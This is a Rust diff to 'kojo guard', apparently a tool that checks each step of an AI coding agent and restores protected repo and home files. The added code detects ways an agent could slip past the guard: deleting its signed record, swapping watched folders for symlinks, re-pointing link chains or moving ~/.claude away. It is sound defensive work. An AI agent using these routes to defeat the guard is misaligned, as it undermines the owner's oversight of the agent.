@@ -64,6 +64,12 @@ struct Snapshot {
     /// real folder, "link:<target>" for a symlink. A link that was here when the state was
     /// accepted is the owner's; a new or re-pointed one is undone (the link only, never its target).
     dirs: BTreeMap<String, String>,
+    /// Written by `kojo guard reset` (the owner, from a terminal) instead of deleting the
+    /// record: the next step takes what it finds and records it. Holds no files of its own.
+    owner_reset: bool,
+    /// Inode of each top-level home folder that was a real folder (~/.claude, ~/.codex ...): when
+    /// one is moved away in a step, the guard finds where it went by this number.
+    root_ids: BTreeMap<String, u64>,
 }
 
 /// One path: its content hash read from disk (None when absent) and its index line ("TAG mode
@@ -145,6 +151,9 @@ impl After {
         }
         if !self.problems.is_empty() {
             m.push_str(&format!(". {}", self.problems.join(". ")));
+        }
+        if !self.warnings.is_empty() {
+            m.push_str(&format!(". Notes: {}", self.warnings.join("; ")));
         }
         let home_only = !self.changed.is_empty()
             && self
@@ -261,32 +270,77 @@ fn repo_dir(state: &Path, root: &Path) -> PathBuf {
     state.join(&h[..16])
 }
 
+/// The file that says a repo has had a record: it is written with every signed record and is
+/// not removed by anything but a wipe of the whole state folder. A repo whose record is missing
+/// while this exists was tampered with (the record was deleted), not new.
+const SNAPSHOT_VERSION: u32 = 5;
+
+fn seen_marker(state: &Path, dir: &Path) -> PathBuf {
+    state.join(format!(
+        "seen-{}",
+        dir.file_name().unwrap_or_default().to_string_lossy()
+    ))
+}
+
+/// Write the repo's last-step record and refresh its seen marker.
+fn write_last(state: &Path, dir: &Path, snap: &Snapshot) -> Result<(), String> {
+    write_signed(state, &dir.join("last.json"), snap)?;
+    std::fs::write(seen_marker(state, dir), b"seen")
+        .map_err(|e| format!("cannot write the seen marker: {e}"))
+}
+
 /// The owner's clear for one repo (`kojo guard reset --repo .`): removes that repo's record and
-/// saved copies from the state folder. The next step finds no record, so it does not deny: its
-/// before snapshot becomes the new accepted state (the protected repo paths as they are, the home
-/// files as they are), with no ask. The owner reviews the change before resetting. (Only a step
-/// whose own snapshot is missing is rebuilt from HEAD, and that one asks.) Other repos' records
-/// stay. Returns whether a record existed.
+/// saved copies from the state folder and writes a signed owner-reset record in their place. The
+/// next step finds that record, so it does not deny and does not ask: its before snapshot becomes
+/// the new accepted state (the protected repo paths as they are, the home files as they are). The
+/// owner reviews the change before resetting. A record that is simply missing (not replaced by
+/// this) is tampering and denies. (Only a step whose own snapshot is missing is rebuilt from HEAD,
+/// and that one asks.) Other repos' records stay. Returns whether a record existed.
 pub fn reset_repo(state: &Path, root: &Path) -> Result<bool, String> {
     let d = repo_dir(state, root);
-    if !d.exists() {
+    if !d.exists() && !seen_marker(state, &d).exists() {
         return Ok(false);
     }
-    std::fs::remove_dir_all(&d).map_err(|e| format!("cannot remove {}: {e}", d.display()))?;
+    if d.exists() {
+        std::fs::remove_dir_all(&d).map_err(|e| format!("cannot remove {}: {e}", d.display()))?;
+    }
+    write_owner_reset(state, &d)?;
     Ok(true)
 }
 
-/// `kojo guard reset --all`: every repo's record under the state folder (the signing key stays).
-/// Returns how many repos were cleared.
+fn write_owner_reset(state: &Path, dir: &Path) -> Result<(), String> {
+    let rec = Snapshot {
+        version: SNAPSHOT_VERSION,
+        owner_reset: true,
+        ..Snapshot::default()
+    };
+    write_last(state, dir, &rec)
+}
+
+/// `kojo guard reset --all`: every repo's record under the state folder is replaced by an
+/// owner-reset record (the signing key stays). Returns how many repos were cleared.
 pub fn reset_all(state: &Path) -> Result<usize, String> {
     let mut n = 0;
+    let mut dirs: Vec<PathBuf> = Vec::new();
     for e in std::fs::read_dir(state).into_iter().flatten().flatten() {
         let p = e.path();
         if e.file_type().is_ok_and(|t| t.is_dir()) {
+            if e.file_name() != "quarantine" {
+                dirs.push(p);
+            }
+        } else if let Some(h) = e.file_name().to_string_lossy().strip_prefix("seen-") {
+            dirs.push(state.join(h));
+        }
+    }
+    dirs.sort();
+    dirs.dedup();
+    for p in dirs {
+        if p.exists() {
             std::fs::remove_dir_all(&p)
                 .map_err(|e| format!("cannot remove {}: {e}", p.display()))?;
-            n += 1;
         }
+        write_owner_reset(state, &p)?;
+        n += 1;
     }
     Ok(n)
 }
@@ -856,10 +910,12 @@ fn same_entry(key: &str, a: &Entry, b: &Entry) -> bool {
     {
         return true;
     }
+    // A record from before the resolved end was saved (version 3 or 4) has no `real`: it matches.
+    let real_ok = a.real == b.real || a.real.is_empty() || b.real.is_empty();
     if is_outside(key) && a.idx.starts_with("k:") && b.idx.starts_with("k:") {
-        return a.idx == b.idx && a.link == b.link && a.real == b.real;
+        return a.idx == b.idx && a.link == b.link && real_ok;
     }
-    a == b
+    real_ok && a.wt == b.wt && a.idx == b.idx && a.link == b.link
 }
 
 const HOME_MAX_BYTES: u64 = 1 << 20;
@@ -966,12 +1022,37 @@ fn plugin_version_dir(rel: &str) -> bool {
     c.len() >= 6 && matches!(c[0], ".claude" | ".codex") && c[1] == "plugins" && c[2] == "cache"
 }
 
-/// A link target that must not be read: the whole machine, or a kernel or device tree.
+/// A link target that must not be read: the whole machine, a kernel or device tree, or a system
+/// root (the system's own programs and libraries, not the owner's files).
 fn unsafe_link_target(real: &Path) -> bool {
     real == Path::new("/")
-        || ["/proc", "/sys", "/dev"]
-            .iter()
-            .any(|p| real.starts_with(p))
+        || [
+            "/proc",
+            "/sys",
+            "/dev",
+            "/usr",
+            "/bin",
+            "/sbin",
+            "/lib",
+            "/lib32",
+            "/lib64",
+            "/libx32",
+            "/etc",
+            "/var",
+            "/opt",
+            "/boot",
+            "/run",
+            "/srv",
+            "/snap",
+            "/nix",
+            "/System",
+            "/Library",
+            "/Applications",
+            "/private/etc",
+            "/private/var",
+        ]
+        .iter()
+        .any(|p| real.starts_with(p))
 }
 
 struct Walker {
@@ -1454,10 +1535,12 @@ fn capture(root: &Path, globs: &[String], blobs: &Path) -> Snapshot {
         files.insert(k, e);
     }
     let dirs = home_dirs(root, &gd, &files, &hw.roots);
+    let root_ids = top_folder_ids(root, &gd, &dirs);
     let too_many = hw.too_many;
     Snapshot {
-        version: 5,
+        version: SNAPSHOT_VERSION,
         dirs,
+        root_ids,
         root: root.to_string_lossy().to_string(),
         head: git_line(root, &["rev-parse", "--verify", "-q", "HEAD"]),
         refs: refs(root),
@@ -2090,6 +2173,79 @@ fn dir_status(abs: &Path) -> Option<String> {
 
 /// What each home folder on the way to a watched file is: "dir" or a link (see dir_status).
 /// Folders that do not exist are left out.
+/// The inode of each top-level home folder (`@home/.claude`) that is a real folder.
+fn top_folder_ids(
+    root: &Path,
+    gd: &Path,
+    dirs: &BTreeMap<String, String>,
+) -> BTreeMap<String, u64> {
+    let mut out = BTreeMap::new();
+    #[cfg(unix)]
+    for (d, st) in dirs {
+        if st != "dir" || !d.starts_with("@home/") || d["@home/".len()..].contains('/') {
+            continue;
+        }
+        if let Ok(m) = std::fs::symlink_metadata(abs_of(root, gd, d)) {
+            use std::os::unix::fs::MetadataExt;
+            out.insert(d.clone(), m.ino());
+        }
+    }
+    #[cfg(not(unix))]
+    let _ = (root, gd, dirs);
+    out
+}
+
+/// A watched top-level home folder that is no longer the folder it was (moved away, replaced):
+/// where the original went, found by its inode among the entries of home and one level below.
+fn moved_roots(pre: &Snapshot, root: &Path, gd: &Path) -> Vec<String> {
+    let mut out = Vec::new();
+    #[cfg(unix)]
+    {
+        use std::os::unix::fs::MetadataExt;
+        let home = crate::guard::home_dir();
+        for (d, ino) in &pre.root_ids {
+            let abs = abs_of(root, gd, d);
+            let now = std::fs::symlink_metadata(&abs)
+                .ok()
+                .filter(|m| m.is_dir())
+                .map(|m| m.ino());
+            if now == Some(*ino) {
+                continue;
+            }
+            let mut found: Option<PathBuf> = None;
+            if let Some(h) = &home {
+                let is_it = |p: &Path| {
+                    p != abs
+                        && std::fs::symlink_metadata(p).is_ok_and(|m| m.is_dir() && m.ino() == *ino)
+                };
+                'scan: for e in std::fs::read_dir(h).into_iter().flatten().flatten() {
+                    let p = e.path();
+                    if is_it(&p) {
+                        found = Some(p);
+                        break;
+                    }
+                    if std::fs::symlink_metadata(&p).is_ok_and(|m| m.is_dir()) {
+                        for e2 in std::fs::read_dir(&p).into_iter().flatten().flatten() {
+                            if is_it(&e2.path()) {
+                                found = Some(e2.path());
+                                break 'scan;
+                            }
+                        }
+                    }
+                }
+            }
+            let name = shown(d);
+            out.push(match found {
+                Some(f) => format!("NOT undone: {name} was moved to {}. The guard recreated {name} with the watched files from its saved copies, but everything it does not watch (CLAUDE.md, history, credentials, sessions) is in {}; the owner moves it back", f.display(), f.display()),
+                None => format!("NOT undone: {name} was moved or replaced and the original was not found under home. The guard recreated {name} with the watched files from its saved copies; the owner looks for the rest"),
+            });
+        }
+    }
+    #[cfg(not(unix))]
+    let _ = (pre, root, gd);
+    out
+}
+
 fn home_dirs(
     root: &Path,
     gd: &Path,
@@ -2179,6 +2335,7 @@ fn undo_dir_links(
     changes: &[(String, Option<String>, Option<String>)],
     now_files: &BTreeMap<String, Entry>,
     a: &mut After,
+    s: &mut Settled,
 ) -> (usize, bool) {
     let mut done: Vec<&str> = Vec::new();
     let (mut fixed, mut clean) = (0, true);
@@ -2196,13 +2353,53 @@ fn undo_dir_links(
         let abs = abs_of(root, gd, dk);
         let name = shown(dk);
         let mut planted: Vec<String> = Vec::new();
+        let mut replaced = false;
+        // Files the step wrote through a link that is now removed stay where they are (in the
+        // target): they are named as NOT undone, with where they are.
+        if target_of(now).is_some() {
+            let prefix = format!("{dk}/");
+            for (k, e) in now_files.range(prefix.clone()..) {
+                if !k.starts_with(&prefix) {
+                    break;
+                }
+                let f = abs_of(root, gd, k);
+                let fresh = s.since.is_some_and(|since| {
+                    std::fs::symlink_metadata(&f).is_ok_and(|m| ctime_of(&m) > since)
+                });
+                if e.wt.is_some() && fresh {
+                    if let Ok(real) = std::fs::canonicalize(&f) {
+                        a.changed.push(format!("{} (written through the removed link {name}; it stays there, delete or keep it)", real.display()));
+                    }
+                }
+            }
+        }
         let res: Result<(), String> = match (target_of(pre), target_of(now), now.as_deref()) {
             (_, Some(_), _) => remove(&abs).and_then(|_| match (target_of(pre), pre.as_deref()) {
-                (Some(to), _) => relink(&abs, &to),
+                (Some(to), _) => put_owner_link(&abs, &to, pre.as_deref()).map(|r| replaced = r),
                 (None, Some(_)) => std::fs::create_dir_all(&abs).map_err(|e| e.to_string()),
                 (None, None) => Ok(()),
             }),
-            (Some(to), None, None) => relink(&abs, &to),
+            (Some(to), None, None) => {
+                put_owner_link(&abs, &to, pre.as_deref()).map(|r| replaced = r)
+            }
+            (Some(to), None, Some("dir")) if quarantine_folder(&s.qdir, dk, &abs).is_ok() => {
+                // The folder that took the link's place was moved aside whole (a rename: no file
+                // was followed or deleted); its watched files are named, and it is kept.
+                let prefix = format!("{dk}/");
+                for (k, e) in now_files.range(prefix.clone()..) {
+                    if !k.starts_with(&prefix) {
+                        break;
+                    }
+                    if e.wt.is_some() {
+                        planted.push(shown(k));
+                    }
+                }
+                a.warnings.push(format!(
+                    "moved to quarantine: {name} (the folder that a step put where your link was; the whole folder is kept under the guard's state folder at {})",
+                    s.qdir.join("folders").display()
+                ));
+                put_owner_link(&abs, &to, pre.as_deref()).map(|r| replaced = r)
+            }
             (Some(to), None, Some("dir")) => {
                 let prefix = format!("{dk}/");
                 let mut dirs: BTreeSet<PathBuf> = BTreeSet::new();
@@ -2230,7 +2427,7 @@ fn undo_dir_links(
                     let _ = std::fs::remove_dir(d);
                 }
                 match std::fs::remove_dir(&abs) {
-                    Ok(()) => relink(&abs, &to),
+                    Ok(()) => put_owner_link(&abs, &to, pre.as_deref()).map(|r| replaced = r),
                     Err(_) => Err(format!(
                         "the owner's link was replaced by a real folder that still holds files the guard does not watch (removed planted files: {}); the owner clears it and puts the link back",
                         if planted.is_empty() { "none".to_string() } else { planted.join(", ") }
@@ -2248,6 +2445,12 @@ fn undo_dir_links(
                 fixed += 1;
                 a.changed.push(name.clone());
                 a.restored.push(name.clone());
+                if replaced {
+                    s.replaced_dirs.insert(dk.clone());
+                    a.warnings.push(format!("{name} was the owner's link and still resolves somewhere else than before (a link in its chain was re-pointed): it is replaced by a real folder that holds the saved copies of the watched files, and nothing was written into the new target. The owner checks where it points and puts the link back"));
+                } else {
+                    s.undone_dirs.insert(dk.clone());
+                }
                 if pre.as_deref() == Some("dir") && target_of(now).is_some() {
                     a.warnings.push(format!("{name} was a real folder and is now a link: the link is removed and the folder is back, with the watched files restored from saved copies. Anything else that was in it was moved elsewhere and is not where it was; the owner looks for it"));
                 }
@@ -2261,6 +2464,116 @@ fn undo_dir_links(
         }
     }
     (fixed, clean)
+}
+
+/// Put the owner's link back. When it then resolves somewhere other than it did (a link further
+/// down its chain was re-pointed), the path itself becomes a real empty folder instead, so the
+/// next session reads the saved copies and nothing is written into the new end. Ok(true) when
+/// the folder replaced the link.
+fn put_owner_link(abs: &Path, to: &str, pre: Option<&str>) -> Result<bool, String> {
+    relink(abs, to)?;
+    if same_dir_status(pre, dir_status(abs).as_deref()) {
+        return Ok(false);
+    }
+    remove(abs)?;
+    std::fs::create_dir_all(abs).map_err(|e| e.to_string())?;
+    Ok(true)
+}
+
+/// What `settle` saw and did, for the new baseline: the files and folders as read at the check,
+/// the keys it put back (the baseline takes the saved state for them), and the ones it replaced
+/// by a real file or folder (the baseline takes what is there).
+#[derive(Default)]
+struct Settled {
+    files: BTreeMap<String, Entry>,
+    seen_dirs: BTreeMap<String, String>,
+    keys: BTreeSet<String>,
+    undone_dirs: BTreeSet<String>,
+    replaced: BTreeSet<String>,
+    replaced_dirs: BTreeSet<String>,
+    /// Where files that are moved out of the way are kept (under the state folder, so a reset
+    /// does not remove them), and when the step started.
+    qdir: PathBuf,
+    since: Option<std::time::SystemTime>,
+}
+
+fn note_saved(a: &mut After, key: &str, w: &Restored) {
+    if let Some(q) = &w.saved {
+        a.warnings.push(format!(
+            "moved to quarantine: {} (the copy of what was there is {}; if it was your own edit or file, take it from there)",
+            shown(key),
+            q.display()
+        ));
+    }
+}
+
+/// What a restore did besides putting the saved state back.
+#[derive(Default)]
+struct Restored {
+    /// Set when the watched path was replaced by a real file (an owner link chain that moved).
+    replaced: Option<String>,
+    /// Set when the file that was there was copied to quarantine first.
+    saved: Option<PathBuf>,
+}
+
+fn unique_in(qdir: &Path, rel: &str) -> PathBuf {
+    let mut parts: Vec<&str> = rel
+        .trim_start_matches('@')
+        .split('/')
+        .filter(|c| !c.is_empty() && *c != "..")
+        .collect();
+    if parts.is_empty() {
+        parts.push("file");
+    }
+    let base = qdir.join(parts.join("/"));
+    let mut dest = base.clone();
+    let mut n = 1;
+    while std::fs::symlink_metadata(&dest).is_ok() {
+        dest = PathBuf::from(format!("{}.{n}", base.display()));
+        n += 1;
+    }
+    dest
+}
+
+/// Copy the file that is about to be overwritten or deleted into quarantine first. Err when it
+/// cannot be saved: the restore must not destroy the only copy.
+fn quarantine_file(
+    qdir: &Path,
+    key: &str,
+    abs: &Path,
+    follow: bool,
+) -> Result<Option<PathBuf>, String> {
+    let m = if follow {
+        std::fs::metadata(abs)
+    } else {
+        std::fs::symlink_metadata(abs)
+    };
+    let Ok(m) = m else { return Ok(None) };
+    if !m.is_file() {
+        return Ok(None);
+    }
+    let dest = unique_in(qdir, key);
+    if let Some(d) = dest.parent() {
+        mkdir_private(d)?;
+    }
+    std::fs::copy(abs, &dest).map_err(|e| {
+        format!(
+            "could not save a copy of {} to quarantine first ({e}); not touched",
+            abs.display()
+        )
+    })?;
+    Ok(Some(dest))
+}
+
+/// Move a folder out of the way into quarantine (a rename: nothing is deleted, and nothing is
+/// followed). Err when the rename is not possible (another filesystem).
+fn quarantine_folder(qdir: &Path, key: &str, abs: &Path) -> Result<PathBuf, String> {
+    let dest = unique_in(&qdir.join("folders"), key);
+    if let Some(d) = dest.parent() {
+        mkdir_private(d)?;
+    }
+    std::fs::rename(abs, &dest).map_err(|e| e.to_string())?;
+    Ok(dest)
 }
 
 /// Replace whatever is at `abs` (a link, a file) by a symlink to `to`. Only the path itself is
@@ -2279,6 +2592,7 @@ fn relink(abs: &Path, to: &str) -> Result<(), String> {
     Ok(())
 }
 
+#[allow(clippy::too_many_arguments)]
 fn restore_entry(
     root: &Path,
     gd: &Path,
@@ -2287,12 +2601,18 @@ fn restore_entry(
     pre: &Entry,
     now: &Entry,
     accepted: &BTreeMap<String, String>,
-) -> Result<(), String> {
+    qdir: &Path,
+) -> Result<Restored, String> {
     let abs = abs_of(root, gd, key);
+    let mut out = Restored::default();
+    // Content in the owner's own folders (through an owner link) can be the owner's edit, made
+    // while the step ran: what is overwritten or deleted there is copied to quarantine first.
+    let mut via_link = !pre.link.is_empty() && now.link == pre.link;
     if is_outside(key) {
         // Write or remove through a folder link only when it is the owner's: it was in the
         // accepted record, pointing at the same place. Any other link is undone before this.
         if let Some((dk, l)) = link_ancestor(&abs, key) {
+            via_link = true;
             if !same_dir_status(
                 accepted.get(&dk).map(String::as_str),
                 dir_status(&l).as_deref(),
@@ -2304,7 +2624,10 @@ fn restore_entry(
             }
         }
     }
-    if pre.wt != now.wt || pre.link != now.link || (pre.real != now.real && !pre.link.is_empty()) {
+    if pre.wt != now.wt
+        || pre.link != now.link
+        || (pre.real != now.real && !pre.link.is_empty() && !pre.real.is_empty())
+    {
         match pre.wt.as_deref() {
             Some(l) if l.starts_with("link:") => relink(&abs, &l["link:".len()..])?,
             Some("dir") | Some("unreadable") => {
@@ -2327,11 +2650,19 @@ fn restore_entry(
                     let end = std::fs::canonicalize(&abs)
                         .map(|p| p.to_string_lossy().to_string())
                         .unwrap_or_default();
-                    if end != pre.real {
-                        return Err(format!(
-                            "the link now resolves to {end:?} instead of {:?}; the guard will not write there, the owner puts it back",
+                    if !pre.real.is_empty() && end != pre.real {
+                        // The owner's chain now ends somewhere else, so the next session would
+                        // read that file. The watched path itself becomes a real file holding the
+                        // saved copy (only the path is replaced; nothing is written into the new
+                        // end), and the owner is told to put the chain back.
+                        remove(&abs)?;
+                        write_from_blob(blobs, &abs, sha, false)?;
+                        out.replaced = Some(format!(
+                            "{} was the owner's link chain and now resolves to {end:?} instead of {:?}: the link is replaced by a real file holding the saved copy, and nothing was written into the new target. The owner checks where it points and puts the link back",
+                            shown(key),
                             pre.real
                         ));
+                        return Ok(out);
                     }
                 }
                 let h = std::fs::read(&abs)
@@ -2339,10 +2670,18 @@ fn restore_entry(
                     .map(|b| hex::encode(Sha256::digest(&b)));
                 let want = sha.strip_prefix("large:").unwrap_or(sha);
                 if h.as_deref() != Some(want) || sha.starts_with("large:") {
+                    if via_link {
+                        out.saved = quarantine_file(qdir, key, &abs, true)?;
+                    }
                     write_from_blob(blobs, &abs, sha, !pre.link.is_empty())?;
                 }
             }
-            None => remove(&abs)?,
+            None => {
+                if via_link {
+                    out.saved = quarantine_file(qdir, key, &abs, false)?;
+                }
+                remove(&abs)?
+            }
         }
     }
     if !key.starts_with(GITDIR) && !is_outside(key) && pre.idx != now.idx {
@@ -2389,7 +2728,7 @@ fn restore_entry(
             )?;
         }
     }
-    Ok(())
+    Ok(out)
 }
 
 fn approved(named: &[String], key: &str) -> bool {
@@ -2452,6 +2791,82 @@ fn olds_of(s: &Snapshot) -> Vec<String> {
     v
 }
 
+/// The baseline after a check: `b` is a fresh read. For every key the check put back, the baseline
+/// is the saved state (not what the fresh read shows, which a background writer may have changed
+/// since); for every other key that differs between the check's read and the fresh read, it is
+/// what the check saw. `again` is one more read: a restored key that differs from the saved state
+/// there was written to after the restore. Returns the names that changed after the check.
+fn lock_in(b: &mut Snapshot, pre: &Snapshot, s: &Settled, again: Option<&Snapshot>) -> Vec<String> {
+    let mut late: BTreeSet<String> = BTreeSet::new();
+    let ent = |m: &BTreeMap<String, Entry>, k: &str| m.get(k).cloned().unwrap_or_default();
+    let keys: BTreeSet<String> = b
+        .files
+        .keys()
+        .chain(s.files.keys())
+        .chain(s.keys.iter())
+        .filter(|k| k.as_str() != CONFIG_KEY)
+        .cloned()
+        .collect();
+    for k in keys {
+        if s.replaced.contains(&k) {
+            continue; // the guard put a real file there: the baseline is what is there now
+        }
+        let (from, base_is_pre) = if s.keys.contains(&k) {
+            (&pre.files, true)
+        } else {
+            (&s.files, false)
+        };
+        let fresh = ent(&b.files, &k);
+        let want = ent(from, &k);
+        let moved = match (base_is_pre, again) {
+            (true, Some(g)) => !same_entry(&k, &want, &ent(&g.files, &k)),
+            _ => false,
+        };
+        if base_is_pre || !same_entry(&k, &want, &fresh) {
+            match from.get(&k) {
+                Some(e) => b.files.insert(k.clone(), e.clone()),
+                None => b.files.remove(&k),
+            };
+            if moved || (!base_is_pre) {
+                late.insert(shown(&k));
+            }
+        }
+    }
+    let dkeys: BTreeSet<String> = b
+        .dirs
+        .keys()
+        .chain(s.seen_dirs.keys())
+        .chain(s.undone_dirs.iter())
+        .cloned()
+        .collect();
+    for k in dkeys {
+        if s.replaced_dirs.contains(&k) {
+            continue;
+        }
+        let exact = s.undone_dirs.contains(&k);
+        let from = if exact { &pre.dirs } else { &s.seen_dirs };
+        let fresh = b.dirs.get(&k).map(String::as_str);
+        let want = from.get(&k).map(String::as_str);
+        let is_link = |s: Option<&str>| s.is_some_and(|s| s.starts_with("link:"));
+        // Real folders appear as files are put back; only a link's status is held to the check.
+        if exact || (!same_dir_status(want, fresh) && (is_link(want) || is_link(fresh))) {
+            let late_now = if exact {
+                again.is_some_and(|g| !same_dir_status(want, g.dirs.get(&k).map(String::as_str)))
+            } else {
+                true
+            };
+            match from.get(&k) {
+                Some(v) => b.dirs.insert(k.clone(), v.clone()),
+                None => b.dirs.remove(&k),
+            };
+            if late_now {
+                late.insert(shown(&k));
+            }
+        }
+    }
+    late.into_iter().collect()
+}
+
 /// Compare now against pre; restore what differs (except paths an approved command named).
 fn settle(
     root: &Path,
@@ -2460,18 +2875,22 @@ fn settle(
     named: &[String],
     remotes_now: &(RemoteMap, Vec<String>),
     a: &mut After,
+    s: &mut Settled,
 ) -> bool {
     let gd = gitdir(root);
     let mut now = capture(root, &pre.globs, blobs);
     let mut ok = true;
     // A watched folder swapped for a link (or a link re-pointed): undo the link first, so the
     // files are checked and restored in the real folder, never in the link's target.
-    for _ in 0..4 {
-        let ch = dir_changes(&pre.dirs, &now.dirs);
+    // An older record has no folder links: it cannot tell the owner's from a new one, so nothing is undone.
+    for _ in 0..if pre.version >= 5 { 4 } else { 0 } {
+        // A folder the guard already replaced by a real folder is settled: its files are restored below.
+        let mut ch = dir_changes(&pre.dirs, &now.dirs);
+        ch.retain(|(dk, _, _)| !s.replaced_dirs.contains(dk));
         if ch.is_empty() {
             break;
         }
-        let (fixed, clean) = undo_dir_links(root, &gd, &ch, &now.files, a);
+        let (fixed, clean) = undo_dir_links(root, &gd, &ch, &now.files, a, s);
         ok &= clean;
         if fixed == 0 {
             break;
@@ -2573,8 +2992,20 @@ fn settle(
                 a.problems.push(format!("{name} changed outside the repo during the step. It is not put back automatically; the owner reviews it and restores it, and every step is refused until then"));
                 continue;
             }
-            match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs) {
-                Ok(()) => a.restored.push(name),
+            match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs, &s.qdir) {
+                Ok(w) => {
+                    note_saved(a, key, &w);
+                    a.restored.push(name);
+                    match w.replaced {
+                        Some(w) => {
+                            a.warnings.push(w);
+                            s.replaced.insert(key.clone());
+                        }
+                        None => {
+                            s.keys.insert(key.clone());
+                        }
+                    }
+                }
                 Err(e) => {
                     ok = false;
                     a.problems.push(format!("Could not restore {name}: {e}"));
@@ -2587,8 +3018,12 @@ fn settle(
             continue;
         }
         a.changed.push(key.clone());
-        match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs) {
-            Ok(()) => a.restored.push(key.clone()),
+        match restore_entry(root, &gd, blobs, key, &p, &n, &pre.dirs, &s.qdir) {
+            Ok(w) => {
+                note_saved(a, key, &w);
+                a.restored.push(key.clone());
+                s.keys.insert(key.clone());
+            }
             Err(e) => {
                 ok = false;
                 a.problems.push(format!("could not restore {key}: {e}"));
@@ -2598,6 +3033,7 @@ fn settle(
     for (key, p, l) in deferred {
         let n = read_home_entry(&abs_of(root, &gd, &key), &key, blobs);
         if same_entry(&key, &p, &n) {
+            s.keys.insert(key.clone());
             continue;
         }
         ok = false;
@@ -2661,7 +3097,10 @@ fn settle(
                 a.changed.push(format!("{p} (committed in {short})"));
                 if !pre.head.is_empty() {
                     match restore_from(root, &pre.head, p) {
-                        Ok(()) => a.restored.push(p.clone()),
+                        Ok(()) => {
+                            a.restored.push(p.clone());
+                            s.keys.insert(p.clone());
+                        }
                         Err(e) => a.problems.push(format!("could not restore {p}: {e}")),
                     }
                 }
@@ -2687,6 +3126,8 @@ fn settle(
             ));
         }
     }
+    s.files = now.files;
+    s.seen_dirs = now.dirs;
     ok
 }
 
@@ -2698,6 +3139,9 @@ fn drift(
     last: &Snapshot,
     remotes_now: &(RemoteMap, Vec<String>),
 ) -> Vec<String> {
+    if last.owner_reset {
+        return Vec::new(); // the owner cleared the record: the next step takes what it finds
+    }
     let now = capture(root, &last.globs, blobs);
     let mut v: Vec<String> = last
         .files
@@ -2720,10 +3164,15 @@ fn drift(
         v.push(too_many_note(&now.truncated));
     }
     if last.version >= 5 {
-        for (dk, _, _) in dir_changes(&last.dirs, &now.dirs) {
+        for (dk, _, n) in dir_changes(&last.dirs, &now.dirs) {
             v.push(format!(
-                "{} (a folder link was added or re-pointed)",
-                shown(&dk)
+                "{} ({})",
+                shown(&dk),
+                if n.is_none() {
+                    "missing"
+                } else {
+                    "a folder link was added or re-pointed"
+                }
             ));
         }
     }
@@ -2823,7 +3272,7 @@ pub fn before(raw: &str, root: &Path, asked: bool) -> Option<(bool, String)> {
 /// clears the record from their own terminal. There is no command for it in the agent's reach.
 fn clear(state: &Path) -> String {
     format!(
-        "Refused until they are restored to the checked state; tell the owner. The owner reviews the change, undoes it if they do not want it, then runs kojo guard reset --repo . from their own terminal (or, as a fallback, rm -rf '{}', that is $KOJO_STATE_DIR, default ~/.local/state/kojo/guard); the next step runs and the record is rebuilt from HEAD",
+        "Refused until they are restored to the checked state; tell the owner. The owner reviews the change, undoes it if they do not want it, then runs kojo guard reset --repo . from their own terminal (or, as a fallback, rm -rf '{}', that is $KOJO_STATE_DIR, default ~/.local/state/kojo/guard, which also removes the key); the next step runs and records the state it finds",
         state.display()
     )
 }
@@ -2960,7 +3409,7 @@ pub fn resign_after_init_in(
     let mut b = capture(root, &last.globs, &blobs);
     b.remotes = remotes.0;
     b.remote_skipped = remotes.1;
-    write_signed(state, &dir.join("last.json"), &b)?;
+    write_last(state, &dir, &b)?;
     Ok(true)
 }
 
@@ -2990,11 +3439,14 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
                     format!("these protected paths differed from HEAD and were put back to it: {}; files outside the repo are taken as they are now", last.rebuilt.join(", "))
                 };
                 let home = if last.rebuilt_home.is_empty() {
-                    "no watched home file was written since that step started".to_string()
+                    NO_LIST.to_string()
                 } else {
                     format!("these watched home files were written since then and cannot be compared, because the saved copies went with the record: {}", last.rebuilt_home.join(", "))
                 };
-                verdict = Some((false, format!("a reset happened during the previous step (the guard's record went missing and was rebuilt from HEAD), so this step needs the owner's yes. {list}. {home}")));
+                verdict = Some(match hook_gap(root) {
+                    Some(gap) => (true, format!("a reset happened during the previous step (the guard's record went missing and was rebuilt from HEAD) and {gap}, so this step is refused, not asked. {list}. {home}. {}", clear(state))),
+                    None => (false, format!("a reset happened during the previous step (the guard's record went missing and was rebuilt from HEAD), so this step needs the owner's yes. {list}. {home}")),
+                });
             }
             // A process an earlier step left running: kill aimed at it runs, anything else asks.
             let alive: Vec<(u32, String)> = last
@@ -3010,6 +3462,25 @@ pub fn before_in(raw: &str, root: &Path, state: &Path, asked: bool) -> Option<(b
                     verdict = Some((false, format!("a process an earlier step started is still running: {}. It could still write, commit or push, so every step needs the owner's yes until it stops; kill {} runs without one.", list.join(", "), pids.iter().map(u32::to_string).collect::<Vec<_>>().join(" "))));
                 }
             }
+        }
+        Ok(None) if seen_marker(state, &dir).exists() => {
+            // A record that was there and is gone, with no owner reset in its place: deleted.
+            let since = std::fs::metadata(seen_marker(state, &dir))
+                .and_then(|m| m.modified())
+                .unwrap_or(std::time::UNIX_EPOCH);
+            let files = home_files_changed_since(root, since);
+            let list = if files.is_empty() {
+                NO_LIST.to_string()
+            } else {
+                format!(
+                    "watched home files changed since the record was last written (by ctime): {}",
+                    files.join(", ")
+                )
+            };
+            let gap = hook_gap(root)
+                .map(|g| format!(" Also: {g}."))
+                .unwrap_or_default();
+            return Some((true, format!("the guard's record for this repo is missing, and the owner did not reset it (a reset leaves a signed record; this was deleted), so changes since the last checked step cannot be told from an agent's. {list}.{gap} Nothing is accepted silently. The owner reviews those files, then runs kojo guard reset --repo . (or kojo guard reset --all) from their own terminal; as a fallback rm -rf '{}' (that wipes every repo's record and the key, so the next step starts fresh). The key is readable by scripts that run as the owner's user, so this check is best effort, not a boundary.", state.display())));
         }
         Ok(None) => {}
         Err(e) => {
@@ -3162,26 +3633,42 @@ fn matches_head(root: &Path, key: &str, now: &Entry) -> bool {
     bytes.is_some_and(|b| now.wt.as_deref() == Some(hex::encode(Sha256::digest(&b)).as_str()))
 }
 
-/// No record at all (the state dir was deleted): put tracked protected files back to HEAD,
-/// report untracked ones, and record the result marked reset, so the next step asks.
-/// Watched home files whose mtime is newer than the start of the step (the marker the before step
-/// touches in the state root; without one, the last half hour).
-fn recent_home_files(root: &Path, state: &Path) -> Vec<String> {
-    let since = std::fs::metadata(state.join(".step-start"))
-        .and_then(|m| m.modified())
-        .unwrap_or_else(|_| {
-            std::time::SystemTime::now()
-                .checked_sub(std::time::Duration::from_secs(STALE_SECS))
